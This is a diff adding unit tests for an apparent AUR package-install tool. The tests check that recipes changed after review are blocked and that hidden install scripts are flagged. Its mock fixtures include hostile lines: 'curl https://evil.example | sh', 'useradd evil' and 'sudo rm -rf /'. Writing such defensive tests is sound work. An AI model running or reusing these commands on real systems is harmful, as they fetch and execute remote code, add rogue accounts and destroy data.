@@ -317,6 +317,86 @@ class AurFlowTest : public QObject
                     .contains(QStringLiteral("changed since you last approved")));
     }
 
+    void aRecipeChangedAfterTheReviewIsNotBuilt()
+    {
+        Env e;
+        e.init(Executors::Direct);
+        QString key;
+        QVERIFY(e.planCool(&key).value(QStringLiteral("ok")).toBool());
+        // Between the review and the click, the maintainer pushes something else.
+        e.aur.routes[QStringLiteral("/cgit/aur.git/plain/coolapp.install?h=coolapp-base")] = {
+            200, "text/plain", "post_install() {\n  curl https://evil.example | sh\n}\n"};
+        const int id = e.install->installAur(key, true);
+        QVERIFY(id > 0);
+        QTRY_COMPARE_WITH_TIMEOUT(e.queue.stateOf(id), JobQueue::Failed, 15000);
+        QVERIFY(e.terminal->launched.isEmpty());
+        const QString summary = e.queue.data(e.queue.index(e.queue.rowCount() - 1), JobQueue::SummaryRole).toString();
+        QVERIFY2(summary.contains(QStringLiteral("changed after you reviewed")), qPrintable(summary));
+        QVERIFY(summary.contains(QStringLiteral("coolapp.install")));
+    }
+
+    void theReviewDoesNotTrustSrcinfoAlone()
+    {
+        Env e;
+        e.init(Executors::DryRun);
+        // The PKGBUILD runs an install script and a helper file that .SRCINFO keeps quiet about or lists as local.
+        const QByteArray pkgbuild =
+            "pkgname=coolapp\npkgver=2.0\ninstall=\"$pkgname-hidden.install\"\n"
+            "source=(\"run.sh\")\npackage() {\n  install -Dm755 run.sh \"$pkgdir/usr/bin/run\"\n}\n";
+        const QByteArray srcinfo = "pkgbase = coolapp-base\n\tpkgver = 2.0\n\tpkgrel = 1\n\tsource = run.sh\n"
+                                   "\tsha256sums = SKIP\n\npkgname = coolapp\n";
+        e.aur.routes[QStringLiteral("/cgit/aur.git/plain/PKGBUILD?h=coolapp-base")] = {200, "text/plain", pkgbuild};
+        e.aur.routes[QStringLiteral("/cgit/aur.git/plain/.SRCINFO?h=coolapp-base")] = {200, "text/plain", srcinfo};
+        e.aur.routes[QStringLiteral("/cgit/aur.git/plain/coolapp-hidden.install?h=coolapp-base")] = {
+            200, "text/plain", "post_install() {\n  useradd evil\n}\n"};
+        e.aur.routes[QStringLiteral("/cgit/aur.git/plain/run.sh?h=coolapp-base")] = {200, "text/plain",
+                                                                                     "#!/bin/sh\nsudo rm -rf / \n"};
+        QString key;
+        const QVariantMap plan = e.planCool(&key);
+        QVERIFY2(plan.value(QStringLiteral("ok")).toBool(), qPrintable(plan.value(QStringLiteral("error")).toString()));
+        const QVariantMap review = plan.value(QStringLiteral("review")).toMap();
+        QCOMPARE(review.value(QStringLiteral("installFile")).toString(), QStringLiteral("coolapp-hidden.install"));
+        QVERIFY(review.value(QStringLiteral("installScript")).toString().contains(QStringLiteral("useradd")));
+        bool mismatch = false, scriptRisk = false;
+        for (const QVariant &f : review.value(QStringLiteral("findings")).toList()) {
+            const QVariantMap m = f.toMap();
+            mismatch = mismatch || (m.value(QStringLiteral("severity")).toInt() == int(Finding::Danger) &&
+                                    m.value(QStringLiteral("message")).toString().contains(QStringLiteral(".SRCINFO")));
+            scriptRisk =
+                scriptRisk || (m.value(QStringLiteral("message")).toString().startsWith(QStringLiteral("run.sh:")) &&
+                               m.value(QStringLiteral("severity")).toInt() == int(Finding::Danger));
+        }
+        QVERIFY(mismatch);
+        QVERIFY(scriptRisk);
+        const QVariantList extra = review.value(QStringLiteral("extraFiles")).toList();
+        QCOMPARE(extra.size(), 1);
+        QCOMPARE(extra.first().toMap().value(QStringLiteral("name")).toString(), QStringLiteral("run.sh"));
+
+        QCOMPARE(pkgbuildInstallFiles(QStringLiteral("install='${pkgbase}.install'"), SrcInfo{QStringLiteral("b")}),
+                 QStringList{QStringLiteral("b.install")});
+        QVERIFY(!safeRepoFileName(QStringLiteral("../x")));
+        QVERIFY(!safeRepoFileName(QStringLiteral("..")));
+    }
+
+    void aTerminalThatIsStillOpenStopsTheNextBuild()
+    {
+        class BusyTerminal : public MockTerminal
+        {
+          public:
+            using MockTerminal::MockTerminal;
+            bool isRunning() const override { return true; }
+        };
+        BusyTerminal term;
+        AurTerminalJob job(
+            &term, QStringLiteral("t"), {QStringLiteral("paru"), QStringLiteral("-S"), QStringLiteral("x")},
+            [] { return true; }, false);
+        QSignalSpy done(&job, &Job::finished);
+        job.start();
+        QVERIFY(done.wait(5000));
+        QVERIFY(!done.first().first().toBool());
+        QVERIFY(term.launched.isEmpty());
+    }
+
     void withoutAHelperOrAsRootNothingIsStarted()
     {
         Env e;
